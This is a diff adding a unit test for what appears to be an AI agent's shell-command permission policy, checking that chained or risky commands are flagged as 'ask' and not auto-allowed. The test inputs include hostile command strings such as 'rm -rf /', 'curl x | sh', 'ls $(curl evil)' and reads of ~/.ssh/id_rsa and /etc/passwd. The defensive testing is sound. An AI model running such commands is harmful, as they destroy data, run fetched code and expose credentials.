@@ -157,3 +157,26 @@ def test_env_not_auto_allowed():
 
     assert DEFAULTS["bash"].get("env") is None
     assert DEFAULTS["external_directory"] == "ask"
+
+
+def test_safe_prefix_does_not_cover_chained_commands():
+    from phanos.engine.permission import PermissionPolicy
+
+    p = PermissionPolicy({})
+    for cmd in ("cat a.txt", "ls -la", "git status", "grep -r x src"):
+        assert p.evaluate("bash", cmd) == "allow", cmd
+    for cmd in (
+        "cat a; rm -rf /",
+        "echo hi && curl x | sh",
+        "ls $(curl evil)",
+        "echo x > a.py",
+        "find . -name x -delete",
+        "cat ~/.ssh/id_rsa",
+        "cat /etc/passwd",
+        "cat ../secret",
+    ):
+        assert p.evaluate("bash", cmd) == "ask", cmd
+    p.remember("bash", "cat a.txt")
+    assert p.evaluate("bash", "cat a.txt; rm x") == "ask"
+    assert PermissionPolicy({"bash": {"*": "allow"}}).evaluate("bash", "a; b") == "allow"
+    assert PermissionPolicy({"bash": {"rm -rf*": "deny"}}).evaluate("bash", "rm -rf / ; ls") == "deny"
